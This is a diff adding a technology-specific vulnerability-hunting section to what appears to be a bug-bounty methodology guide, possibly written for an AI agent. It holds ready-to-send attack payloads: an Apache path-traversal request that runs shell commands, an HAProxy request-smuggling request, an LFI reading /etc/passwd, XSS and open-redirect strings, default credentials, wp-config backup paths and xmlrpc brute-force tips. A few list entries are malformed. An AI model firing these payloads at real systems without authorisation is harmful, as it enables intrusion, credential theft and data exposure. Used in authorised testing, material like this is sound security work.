@@ -322,6 +322,139 @@ When you confirm a misc primitive at A, **immediately** ask: what state-machine,
 
 ---
 
+## Technology-Specific Bug Hunting (CMS / App Servers)
+
+When you fingerprint a specific technology, check these known vulnerability patterns:
+
+### Apache HTTP Server
+**Detection:** `Server: Apache` header, 404 page version disclosure.
+**CVEs:**
+- CVE-2021-41773 / CVE-2021-42013 — Path traversal → RCE via `/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh`
+```http
+POST /cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh HTTP/1.1
+Host: target
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 7
+
+echo;id
+```
+
+### Nginx
+**Detection:** `Server: nginx` header, 404 page.
+**Common misconfigs:**
+- Directory traversal: `/folder1../folder2/static/main.css`
+- Open redirects: `/%5cevil.com`, `////evil.com`, `///evil.com`, `//evil.com`, `/evil.com`
+- Status page: `/nginx_status`
+
+### Confluence
+**Detection:** `/login.action?os_destination=%2F` → find `<meta name="ajs-version-number" content="X.X.X">`
+**CVEs:**
+- CVE-2022-26134 — RCE via OGNL injection
+- CVE-2021-26085 — Arbitrary file read: `/s/test/_/;/WEB-INF/web.xml`
+
+### Jira
+**Detection:** `/secure/Dashboard.jspa` → `<meta name="ajs-version-number" content="X.X.X">`
+**CVEs:**
+- CVE-2017-9506 / CVE-2019-8451 — SSRF via gadget endpoints
+- CVE-2019-8449 — User info disclosure: `/rest/api/latest/groupuserpicker?query=1`
+- CVE-2019-8442 — Info disclosure: `/s/.../_/META-INF/maven/.../pom.xml`
+- CVE-2019-11581 — Template injection (SSTI)
+- CVE-2019-3396 — Path traversal via tinymce widget preview
+- CVE-2020-14181/14178/14179 — User/project enumeration
+
+### Grafana
+**Detection:** `/login` → JSON body `"version":"X.X.X"`
+**CVEs:**
+- CVE-2021-41174 — Reflected XSS in dashboard snapshot
+- CVE-2020-13379 — DoS via avatar endpoint
+- CVE-2020-11110 — Stored XSS via snapshot API
+- CVE-2019-15043 — Unauthenticated API snapshots
+- Default credentials: `admin` / `admin`
+- Signup enabled: `/signup`
+
+### Jenkins
+**Detection:** `X-Jenkins` header. Version in header or `/login`.
+**CVEs & checks:**
+- CVE-2015-8103 — Deserialization RCE (≤1.638): ysoserial → CommonsCollections1
+- CVE-2018-1000861 — Auth bypass: `/securityRealm/user/admin/search/index?q=a`
+- CVE-2019-1003030 — CheckScript RCE (≤2.63)
+- Default credentials: `admin` / `admin`
+- Unauthenticated dashboard access
+
+### HAProxy
+**Detection:** No standard header.
+**CVE-2021-40346** — HTTP Request Smuggling (integer overflow):
+```http
+POST /index.html HTTP/1.1
+Host: abc.com
+Content-Length0aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa:
+Content-Length: 60
+
+GET /admin/add_user.py HTTP/1.1
+Host: abc.com
+abc: xyz
+```
+
+### Joomla
+**Detection:** `<meta name="generator" content="Joomla! - Open Source Content Management" />`
+**Version:** `/administrator/manifests/files/joomla.xml`
+**Plugin version:** `/administrator/components/com_NAMEPLUGIN/NAMEPLUGIN.xml`
+**Theme version:** `/templates/THEMENAME/style.css` or `/templates/THEMENAME/readme.txt`
+**Config file:** `/configuration.php-dist`
+**Database files:** `/libraries/joomla/database/`
+
+### WordPress
+**Detection:** `/wp-login.php`, links to `/wp-content/`
+**Version:** `/feed`, `/?feed=rss2`
+**Plugin version:** `/wp-content/plugins/PLUGINNAME/readme.txt`
+**Theme version:** `/wp-content/themes/THEMENAME/style.css`
+**Log file:** `/wp-content/debug.log`
+**Backup wp-config:** `.wp-config.php.swp`, `wp-config.inc`, `wp-config.old`, `wp-config.txt`, `, `, `wp-config.php.bak`, `wp-config.php.dist`, `wp-config.php.inc`, `wp-config.php.old`, `wp-config.php.save`, `wp-config.php.swp`, `wp-config.php.txt`, `wp-config.php.zip`, `wp-config.php.html`, `wp-config.php~`
+**Username enumeration:** `/?author=1` or `/wp-json/wp/v2/users`
+**Bruteforce:** `/wp-login.php` or `/xmlrpc.php` (system.multicall batches 1000 creds/request)
+**XSPA:** `pingback.ping` via xmlrpc
+**Registration:** `/wp-login.php?action=register`
+
+### Moodle
+**Detection:** `<meta name="keywords" content="moodle,`
+**CVEs:**
+- Reflected XSS: `/mod/lti/auth.php?redirect_uri=javascript:alert(1)`
+- Open redirect: `/mod/lti/auth.php?redirect_uri=https://evil.com`
+- LFI: `/filter/jmol/js/jsmol/php/jsmol.php?call=getRawDataFromDatabase&query=file:///etc/passwd`
+
+### Zend Framework
+**Config files:** Check for exposed configuration.
+
+### AEM (Adobe Experience Manager)
+**Detection:** Look for `/libs/granite/core/content/login.html`, `/crx/de/index.jsp`, `/system/console/bundles`.
+
+### Drupal
+**Detection:** `X-Generator: Drupal`, `/core/install.php`, `/user/login`.
+
+## CVE Hunting Methodology
+
+When a specific technology is fingerprinted, run a structured CVE hunt:
+
+**Input:** `alive-domains.txt` (already produced from recon)
+
+**Run nuclei by category** (store results separately)
+```bash
+nuclei -l alive-domains.txt -t nuclei-templates/http/misconfiguration -o misconfig.txt
+nuclei -l alive-domains.txt -t nuclei-templates/http/exposed-panels -o panels.txt
+nuclei -l alive-domains.txt -t nuclei-templates/http/cves -o cves.txt
+nuclei -l alive-domains.txt -t nuclei-templates/http/technologies -o tech.txt
+```
+
+**Identify interesting technologies** from tech.txt (e.g., Jira, WordPress, Jenkins, Grafana)
+
+**Check version** on the live endpoint (headers, 404 page, login page meta tags)
+
+**Search for exploits**: `technology version exploit`, `CVE-XXXX-XXXX PoC`
+
+**Check Twitter** for recent PoCs: `CVE-XXXX-XXXX poc` or `CVE-XXXX-XXXX exploit`
+
+7. **Verify with manual testing** before reporting
+
 ## Validation Subagent
 
 Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
